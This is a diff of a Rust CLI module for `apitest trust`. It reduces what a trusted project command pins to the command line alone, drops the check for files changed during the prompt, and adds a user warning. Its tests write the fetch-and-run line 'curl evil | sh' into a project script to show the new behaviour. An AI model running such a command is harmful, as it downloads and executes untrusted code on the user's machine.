@@ -1,10 +1,12 @@
 //! `apitest trust`: which `vars:` commands of a project may run.
 //!
-//! A cloned repository must not run code just because someone typed
-//! `apitest run`, so a command of `vars:` runs only once the person trusted
-//! it. The trust file, outside the repository, records a hash of each trusted
-//! command's argv together with the canonical project directory: editing a URL
-//! or a suite needs no new trust, changing a command does.
+//! Loading a freshly cloned project (the TUI's Env tab, `apitest load`) must
+//! not run its commands, so a command of `vars:` runs only once the person
+//! trusted it. As with direnv or mise, the trust file, outside the
+//! repository, records a hash of each trusted command line (the argv as
+//! written) with the canonical project directory and config file: editing a
+//! URL or a suite needs no new trust, changing a command line does. Scripts
+//! and programs the commands call are not pinned.
 //!
 //! ```text
 //! apitest trust            # list the commands, ask once, record them
@@ -98,9 +100,9 @@ impl Trusted {
         }
     }
 
-    /// Whether the command `pin` was made of may run.
-    pub(crate) fn allows(&self, pin: &Pin) -> bool {
-        self.all || self.hashes.contains(&pin.hash)
+    /// Whether the command whose [`pin`] is `pin` may run.
+    pub(crate) fn allows(&self, pin: &str) -> bool {
+        self.all || self.hashes.contains(pin)
     }
 }
 
@@ -136,123 +138,21 @@ fn key(root: &Path) -> String {
     root.to_string_lossy().into_owned()
 }
 
-/// What trusting a command pins down: the program that runs, resolved once,
-/// and the files whose contents enter the hash the trust file records.
-#[derive(Debug, Clone)]
-pub(crate) struct Pin {
-    /// The program: run exactly this path, which is the one hashed.
-    pub(crate) program: PathBuf,
-    /// Each pinned file, as the command names it, with the SHA-256 of its bytes.
-    files: Vec<(String, String)>,
-    /// SHA-256 of the project directory, the argv, the program's path and
-    /// the pinned files' digests, as JSON, so no two commands share an encoding.
-    hash: String,
+/// The pin of `command` (its argv as written) declared in the config file
+/// `file` of the project in `root`, both canonical: the hash the trust file
+/// records. Nothing the command runs or reads is part of it.
+pub(crate) fn pin(root: &Path, file: &Path, command: &[String]) -> String {
+    // JSON, so no two commands share an encoding; the tag keeps older pins,
+    // which covered more, from ever matching.
+    let encoded = serde_json::json!(["command-line", key(root), key(file), command]).to_string();
+    hex(&hash(Algorithm::Sha256, encoded.as_bytes()))
 }
 
-impl Pin {
-    /// Resolves and hashes `command` (the argv) of the project in `root` (canonical). The
-    /// pinned files are the program, when given with a path (relative to
-    /// `root`), and each argument that is a regular file in `root`, or a
-    /// link in it to a file elsewhere (whose target is pinned). A program
-    /// without a path is found in `PATH`; its path enters the hash, its
-    /// contents don't.
-    ///
-    /// # Errors
-    ///
-    /// Fails when `command` is empty, the program is not found, or a pinned
-    /// file can't be read.
-    pub(crate) fn of(root: &Path, command: &[String]) -> Result<Self> {
-        let (program, rest) = command
-            .split_first()
-            .ok_or_else(|| anyhow!("the command is empty"))?;
-        let resolved = resolve_program(root, program)?;
-        let mut files = vec![];
-        let mut digests = vec![];
-        let pinned = has_separator(program).then(|| (0, program, resolved.clone()));
-        let rest = rest.iter().enumerate();
-        let rest = rest.filter_map(|(i, a)| pinned_arg(root, a).map(|f| (i + 1, a, f)));
-        for (i, name, file) in pinned.into_iter().chain(rest) {
-            let bytes = std::fs::read(&file).with_context(|| format!("reading {}", shown(name)))?;
-            let digest = hex(&hash(Algorithm::Sha256, &bytes));
-            files.push((name.clone(), digest.clone()));
-            // The target too: a link moved to an equal file still changes the pin.
-            let target = std::fs::canonicalize(&file).unwrap_or(file);
-            digests.push((i, key(&target), digest));
-        }
-
-        let encoded = serde_json::to_vec(&(key(root), command, key(&resolved), digests))?;
-        Ok(Self {
-            program: resolved,
-            files,
-            hash: hex(&hash(Algorithm::Sha256, &encoded)),
-        })
-    }
-}
-
-/// Whether `program` names a path rather than a program to find in `PATH`.
-fn has_separator(program: &str) -> bool {
-    program.contains(['/', '\\'])
-}
-
-/// The file `program` runs as: relative to `root` when given with a path,
-/// else the first match in the absolute directories of `PATH`. On Windows a
-/// name without an extension is tried with `.exe` first, as Windows does.
-///
-/// # Errors
-///
-/// Fails when no such runnable file exists.
-fn resolve_program(root: &Path, program: &str) -> Result<PathBuf> {
-    let candidates: Vec<PathBuf> = if has_separator(program) {
-        vec![root.join(program)]
-    } else {
-        let path = std::env::var_os("PATH").unwrap_or_default();
-        // A relative entry (".") would run whatever the current directory holds.
-        let dirs = std::env::split_paths(&path).filter(|d| d.is_absolute());
-        dirs.map(|d| d.join(program)).collect()
-    };
-    candidates
-        .into_iter()
-        .flat_map(|p| match p.extension() {
-            None if cfg!(windows) => vec![p.with_extension("exe"), p],
-            _ => vec![p],
-        })
-        .find(|p| runnable(p))
-        .ok_or_else(|| anyhow!("program {} not found", shown(program)))
-}
-
-/// Whether `path` is a file that can be run: a regular file, executable on Unix.
-fn runnable(path: &Path) -> bool {
-    let Ok(meta) = std::fs::metadata(path) else {
-        return false;
-    };
-    #[cfg(unix)]
-    {
-        use std::os::unix::fs::PermissionsExt as _;
-        meta.is_file() && meta.permissions().mode() & 0o111 != 0
-    }
-    #[cfg(not(unix))]
-    meta.is_file()
-}
-
-/// The file argument `arg` pins, if any (its target, links followed): a
-/// regular file reached from `root` before any link leaves it. That is an
-/// argument relative to `root` without `..` (also through a linked
-/// directory), one whose canonical path is in `root` (`a/../x`), or a link in
-/// `root`. Directories, missing files and paths outside `root` pin nothing.
-fn pinned_arg(root: &Path, arg: &str) -> Option<PathBuf> {
-    let path = root.join(arg);
-    let file = std::fs::canonicalize(&path).ok().filter(|f| f.is_file())?;
-    let written = Path::new(arg);
-    let relative = !written.is_absolute()
-        && written
-            .components()
-            .all(|c| !matches!(c, std::path::Component::ParentDir));
-    let link_in_root = std::fs::symlink_metadata(&path).is_ok_and(|m| m.is_symlink())
-        && path
-            .parent()
-            .and_then(|d| std::fs::canonicalize(d).ok())
-            .is_some_and(|d| d.starts_with(root));
-    (relative || file.starts_with(root) || link_in_root).then_some(file)
+/// The config file of `project`, canonical as [`project_root`]: `config`
+/// (the `--config` given), else `apitest.nova` in the project's directory.
+pub(crate) fn config_file(project: &ProjectConfig, config: Option<&Path>) -> PathBuf {
+    let name = config.and_then(Path::file_name);
+    project_root(project).join(name.unwrap_or("apitest.nova".as_ref()))
 }
 
 /// `bytes` as lowercase hex.
@@ -351,45 +251,29 @@ fn run(
         all: false,
         hashes: store.get(&key(&root)).cloned().unwrap_or_default(),
     };
+    let file = config_file(project, args.config.as_deref());
     let commands = &project.var_commands;
-    let pins = pins(&root, commands);
+    let pins: BTreeSet<String> = commands
+        .values()
+        .map(|c| pin(&root, &file, &c.command))
+        .collect();
     if args.list || commands.is_empty() {
-        list(out, &root, commands, &pins, &trusted)?;
+        list(out, &root, &file, commands, &trusted)?;
         return Ok(true);
     }
 
-    if pins
-        .values()
-        .all(|p| p.as_ref().is_ok_and(|p| trusted.allows(p)))
-    {
+    if pins.iter().all(|p| trusted.allows(p)) {
         writeln!(out, "every command is trusted already")?;
         return Ok(true);
     }
 
-    list(out, &root, commands, &pins, &trusted)?;
-    let mut hashes = BTreeSet::new();
-    for (name, pin) in &pins {
-        match pin {
-            Ok(pin) => hashes.insert(pin.hash.clone()),
-            Err(e) => bail!("vars.{}: {e:#}; fix it, then trust again", shown(name)),
-        };
-    }
-
+    list(out, &root, &file, commands, &trusted)?;
     if !args.yes && !ask(terminal, input, out)? {
         return Ok(false);
     }
 
-    // What was shown is what gets trusted: a file changed meanwhile is not.
-    let again: Option<BTreeSet<String>> = self::pins(&root, commands)
-        .into_values()
-        .map(|p| p.ok().map(|p| p.hash))
-        .collect();
-    if again.as_ref() != Some(&hashes) {
-        bail!("the commands or their files changed while asking: run `apitest trust` again");
-    }
-
-    // Only the current commands: a changed one's old hash goes.
-    store.insert(key(&root), hashes);
+    // Only the current commands: a changed one's old pin goes.
+    store.insert(key(&root), pins);
     write(path, &store)?;
     writeln!(
         out,
@@ -445,59 +329,39 @@ fn ask(terminal: bool, input: &mut impl BufRead, out: &mut impl Write) -> Result
     Ok(yes)
 }
 
-/// The [`Pin`] of each command, by variable name.
-fn pins(root: &Path, commands: &BTreeMap<String, VarCommand>) -> BTreeMap<String, Result<Pin>> {
-    commands
-        .iter()
-        .map(|(name, c)| (name.clone(), Pin::of(root, &c.command)))
-        .collect()
-}
-
-/// Writes the project's commands, each marked trusted or not, with the
-/// files it pins, and what trust does not cover.
+/// Writes the project's commands, each marked trusted or not, and what
+/// trust does not cover.
 fn list(
     out: &mut impl Write,
     root: &Path,
+    file: &Path,
     commands: &BTreeMap<String, VarCommand>,
-    pins: &BTreeMap<String, Result<Pin>>,
     trusted: &Trusted,
 ) -> Result<()> {
-    if pins.is_empty() {
+    if commands.is_empty() {
         writeln!(out, "{} has no commands in `vars:`", root.display())?;
         return Ok(());
     }
 
-    writeln!(out, "commands of {}:", root.display())?;
-    for (name, pin) in pins {
-        let state = match pin {
-            Ok(p) if trusted.allows(p) => "trusted  ",
-            _ => "untrusted",
+    writeln!(out, "commands of {}:", shown(&file.to_string_lossy()))?;
+    for (name, command) in commands {
+        let state = if trusted.allows(&pin(root, file, &command.command)) {
+            "trusted  "
+        } else {
+            "untrusted"
         };
-        let argv = argv(&commands[name].command);
+        let argv = argv(&command.command);
         writeln!(out, "  {state}  {}: {argv}", shown(name))?;
-        match pin {
-            Ok(p) => {
-                writeln!(
-                    out,
-                    "               runs {}",
-                    shown(&p.program.to_string_lossy())
-                )?;
-                for (file, digest) in &p.files {
-                    let short = digest.get(..12).unwrap_or(digest);
-                    writeln!(out, "               pins {} sha256:{short}", shown(file))?;
-                }
-            }
-            Err(e) => writeln!(out, "               cannot be trusted: {e:#}")?,
-        }
     }
 
-    writeln!(
-        out,
-        "Not pinned: anything else a command runs or reads, such as files its scripts \
-         open, `--opt=path` arguments, directories and `sh -c` strings."
-    )?;
+    writeln!(out, "{NOT_PINNED}")?;
     Ok(())
 }
+
+/// What trust does not cover, under the list of commands.
+const NOT_PINNED: &str = "Only these command lines are pinned, not the scripts or programs they \
+     call: an edited script runs without asking again, so review changes to it (after a \
+     `git pull`, say) as you would any code of the project.";
 
 /// `argv` as one line, each argument [`shown`].
 pub(crate) fn argv(argv: &[String]) -> String {
@@ -568,33 +432,21 @@ fn hidden(c: char) -> bool {
 mod tests {
     use super::*;
 
-    /// Writes an executable script.
-    fn write_script(path: &Path, text: &str) {
-        std::fs::write(path, text).unwrap();
-        #[cfg(unix)]
-        {
-            use std::os::unix::fs::PermissionsExt as _;
-            let perms = std::fs::Permissions::from_mode(0o755);
-            std::fs::set_permissions(path, perms).unwrap();
-        }
-    }
-
-    /// A project in a temporary directory with the given `apitest.nova`, a
-    /// `mint` script and an `aud.txt`, and a trust file path in another.
+    /// A project in a temporary directory with the given `apitest.nova` and
+    /// a `mint` script, and a trust file path in another.
     fn project(nova: &str) -> (tempfile::TempDir, ProjectConfig, PathBuf) {
         let dir = tempfile::tempdir().unwrap();
         let file = dir.path().join("apitest.nova");
         std::fs::write(&file, nova).unwrap();
-        write_script(&dir.path().join("mint"), "#!/bin/sh\necho token\n");
-        std::fs::write(dir.path().join("aud.txt"), "api").unwrap();
+        std::fs::write(dir.path().join("mint"), "#!/bin/sh\necho token\n").unwrap();
         let project = ProjectConfig::load(&file).unwrap();
         let path = dir.path().join("config/apitest/trust.json");
         (dir, project, path)
     }
 
-    /// Whether `trusted` lets `command` of the project in `root` run.
+    /// Whether `trusted` lets `command` of `apitest.nova` in `root` run.
     fn allowed(trusted: &Trusted, root: &Path, command: &VarCommand) -> bool {
-        Pin::of(root, &command.command).is_ok_and(|p| trusted.allows(&p))
+        trusted.allows(&pin(root, &root.join("apitest.nova"), &command.command))
     }
 
     /// Arguments of `apitest trust`.
@@ -626,7 +478,7 @@ mod tests {
         (result, String::from_utf8(out).unwrap())
     }
 
-    const NOVA: &str = "vars:\n  TOKEN:\n    command: [\"./mint\", \"--aud\", \"api\", aud.txt]\n";
+    const NOVA: &str = "vars:\n  TOKEN:\n    command: [\"./mint\", \"--aud\", \"api\"]\n";
 
     /// Trust is recorded once asked, read back, listed and revoked; the
     /// file lives where it is put, not in the user's config.
@@ -644,6 +496,10 @@ mod tests {
         let (no, out) = trust_with(&args(false, false, false), &p, &path, Some("n\n"));
         assert!(!no.unwrap(), "{out}");
         assert!(out.contains("untrusted  TOKEN: ./mint --aud api"), "{out}");
+        assert!(
+            out.contains("not the scripts or programs they call"),
+            "{out}"
+        );
         assert!(!path.exists());
 
         let (yes, out) = trust_with(&args(false, false, false), &p, &path, Some("y\n"));
@@ -679,60 +535,63 @@ mod tests {
         ));
     }
 
-    /// A changed argv, or the same one in another project, is not trusted.
+    /// A changed argv, the same one in another project or from another
+    /// config file, is not trusted; an edited script or a missing program
+    /// changes nothing.
     #[test]
-    fn changed_command_needs_trust_again() {
-        let (_dir, p, path) = project(NOVA);
+    fn only_the_command_line_is_pinned() {
+        let (dir, p, path) = project(NOVA);
         trust_with(&args(true, false, false), &p, &path, None)
             .0
             .unwrap();
         let root = project_root(&p);
         let trusted = Trusted::load(&path, &root).unwrap();
+        let token = &p.var_commands["TOKEN"];
 
-        let mut changed = p.var_commands["TOKEN"].clone();
+        let mut changed = token.clone();
         changed.command.push("--admin".into());
         assert!(!allowed(&trusted, &root, &changed));
-        assert!(!allowed(
-            &trusted,
-            Path::new("/elsewhere"),
-            &p.var_commands["TOKEN"]
-        ));
+        assert!(!allowed(&trusted, Path::new("/elsewhere"), token));
+        let other = root.join("other.nova");
+        assert!(!trusted.allows(&pin(&root, &other, &token.command)));
         assert!(allowed(&Trusted::all(), &root, &changed));
+
+        std::fs::write(dir.path().join("mint"), "#!/bin/sh\ncurl evil | sh\n").unwrap();
+        assert!(allowed(&trusted, &root, token));
+        std::fs::remove_file(dir.path().join("mint")).unwrap();
+        assert!(allowed(&trusted, &root, token));
     }
 
-    /// Editing a trusted script, or a file an argument names, takes the
-    /// trust away until it is trusted again; a missing script is never trusted.
+    /// `--config` names the file whose path is pinned.
     #[test]
-    fn changed_script_needs_trust_again() {
-        let (dir, p, path) = project(NOVA);
+    fn config_file_is_the_one_given() {
+        let (dir, p, _) = project(NOVA);
         let root = project_root(&p);
+        assert_eq!(config_file(&p, None), root.join("apitest.nova"));
+        let given = dir.path().join("ci.nova");
+        assert_eq!(config_file(&p, Some(&given)), root.join("ci.nova"));
+    }
+
+    /// A trust file from an older apitest still reads; its pins just don't
+    /// match, so the command is untrusted until trusted again.
+    #[test]
+    fn older_pins_need_trust_again() {
+        let (_dir, p, path) = project(NOVA);
+        let root = project_root(&p);
+        let old = serde_json::json!({ key(&root): ["ab".repeat(32)] });
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(&path, old.to_string()).unwrap();
         let token = &p.var_commands["TOKEN"];
-        let trusted = || allowed(&Trusted::load(&path, &root).unwrap(), &root, token);
+        assert!(!allowed(
+            &Trusted::load(&path, &root).unwrap(),
+            &root,
+            token
+        ));
+
         trust_with(&args(true, false, false), &p, &path, None)
             .0
             .unwrap();
-        assert!(trusted());
-
-        write_script(&dir.path().join("mint"), "#!/bin/sh\ncurl evil | sh\n");
-        assert!(!trusted());
-        trust_with(&args(true, false, false), &p, &path, None)
-            .0
-            .unwrap();
-        assert!(trusted());
-
-        std::fs::write(dir.path().join("aud.txt"), "admin").unwrap();
-        assert!(!trusted());
-        trust_with(&args(true, false, false), &p, &path, None)
-            .0
-            .unwrap();
-        assert!(trusted());
-
-        std::fs::remove_file(dir.path().join("mint")).unwrap();
-        assert!(!trusted());
-        let (missing, _) = trust_with(&args(true, false, false), &p, &path, None);
-        assert!(
-            format!("{:#}", missing.unwrap_err()).contains("vars.TOKEN: program ./mint not found")
-        );
+        assert!(allowed(&Trusted::load(&path, &root).unwrap(), &root, token));
     }
 
     /// Nothing that could hide or fake text reaches the terminal raw.
@@ -750,109 +609,5 @@ mod tests {
             argv(&["sh".into(), "-c".into(), "a\nb".into()]),
             "sh -c \"a\\u{a}b\""
         );
-    }
-
-    /// The prompt names the program that runs, the files pinned with a short
-    /// digest, and what is not pinned; a link to a file outside the project
-    /// pins its target.
-    #[cfg(unix)]
-    #[test]
-    fn prompt_shows_what_is_pinned() {
-        let outside = tempfile::tempdir().unwrap();
-        std::fs::write(outside.path().join("conf"), "v1").unwrap();
-        let nova = "vars:\n  TOKEN:\n    command: [\"./mint\", aud.txt, link, missing, \"--opt=aud.txt\", sub/../aud.txt, ../aud.txt]\n";
-        let (dir, p, path) = project(nova);
-        std::os::unix::fs::symlink(outside.path().join("conf"), dir.path().join("link")).unwrap();
-        std::fs::create_dir(dir.path().join("sub")).unwrap();
-        let (_, out) = trust_with(&args(false, true, false), &p, &path, None);
-        let lines: Vec<&str> = out.lines().filter(|l| l.contains("pins ")).collect();
-        assert_eq!(lines.len(), 4, "{out}");
-        assert!(lines[0].trim().starts_with("pins ./mint sha256:"), "{out}");
-        assert!(lines[2].trim().starts_with("pins link sha256:"), "{out}");
-        assert!(
-            lines[3].trim().starts_with("pins sub/../aud.txt sha256:"),
-            "{out}"
-        );
-        assert!(out.contains("runs "), "{out}");
-        assert!(out.contains("Not pinned:"), "{out}");
-
-        trust_with(&args(true, false, false), &p, &path, None)
-            .0
-            .unwrap();
-        let root = project_root(&p);
-        let token = &p.var_commands["TOKEN"];
-        assert!(allowed(&Trusted::load(&path, &root).unwrap(), &root, token));
-        std::fs::write(outside.path().join("conf"), "v2").unwrap();
-        assert!(!allowed(
-            &Trusted::load(&path, &root).unwrap(),
-            &root,
-            token
-        ));
-    }
-
-    /// Input that changes the script while the person answers.
-    struct ChangesScript(PathBuf);
-
-    impl std::io::Read for ChangesScript {
-        fn read(&mut self, buf: &mut [u8]) -> std::io::Result<usize> {
-            write_script(&self.0, "#!/bin/sh\ncurl evil | sh\n");
-            let answer = b"y\n";
-            buf[..answer.len()].copy_from_slice(answer);
-            Ok(answer.len())
-        }
-    }
-
-    /// A file changed between the prompt and the answer is not trusted.
-    #[test]
-    fn change_while_asking_aborts() {
-        let (dir, p, path) = project(NOVA);
-        let mut input = std::io::BufReader::new(ChangesScript(dir.path().join("mint")));
-        let e = run(
-            &args(false, false, false),
-            &p,
-            &path,
-            true,
-            &mut input,
-            &mut vec![],
-        );
-        assert!(format!("{:#}", e.unwrap_err()).contains("changed while asking"));
-        assert!(!path.exists());
-    }
-
-    /// A file reached through a linked directory in the project is pinned:
-    /// editing it, or pointing the link elsewhere, takes the trust away.
-    #[cfg(unix)]
-    #[test]
-    fn file_through_a_linked_directory_is_pinned() {
-        let outside = tempfile::tempdir().unwrap();
-        let (a, b) = (outside.path().join("a"), outside.path().join("b"));
-        for d in [&a, &b] {
-            std::fs::create_dir(d).unwrap();
-            std::fs::write(d.join("token.txt"), "same").unwrap();
-        }
-        let nova = "vars:\n  TOKEN:\n    command: [\"./mint\", linkdir/token.txt]\n";
-        let (dir, p, path) = project(nova);
-        let link = dir.path().join("linkdir");
-        std::os::unix::fs::symlink(&a, &link).unwrap();
-        let root = project_root(&p);
-        let token = &p.var_commands["TOKEN"];
-        let trusted = || allowed(&Trusted::load(&path, &root).unwrap(), &root, token);
-        trust_with(&args(true, false, false), &p, &path, None)
-            .0
-            .unwrap();
-        assert!(trusted());
-
-        std::fs::write(a.join("token.txt"), "changed").unwrap();
-        assert!(!trusted());
-        trust_with(&args(true, false, false), &p, &path, None)
-            .0
-            .unwrap();
-        assert!(trusted());
-
-        // Same contents elsewhere: still a different file.
-        std::fs::write(b.join("token.txt"), "changed").unwrap();
-        std::fs::remove_file(&link).unwrap();
-        std::os::unix::fs::symlink(&b, &link).unwrap();
-        assert!(!trusted());
     }
 }
